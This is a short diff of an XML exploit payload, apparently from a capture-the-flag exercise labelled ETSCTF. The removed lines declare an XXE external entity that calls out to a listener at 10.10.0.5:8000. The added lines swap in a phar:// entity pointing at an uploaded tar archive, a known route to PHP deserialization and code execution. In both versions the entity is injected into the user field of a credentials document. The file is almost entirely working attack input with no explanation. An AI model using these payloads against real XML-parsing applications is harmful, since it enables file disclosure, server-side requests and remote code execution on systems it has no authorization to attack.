@@ -1,8 +1,7 @@
-<?xml version="1.0"?>
-<!DOCTYPE test [
-    <!ENTITY xxe SYSTEM "http://10.10.0.5:8000">
-]>
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "phar://tmp/ETSCTF-10.10.0.110.tar/ETSCTF" >]>
 <creds>
     <user>&xxe;</user>
-    <pass>admin</pass>
+    <pass>mypass</pass>
 </creds>
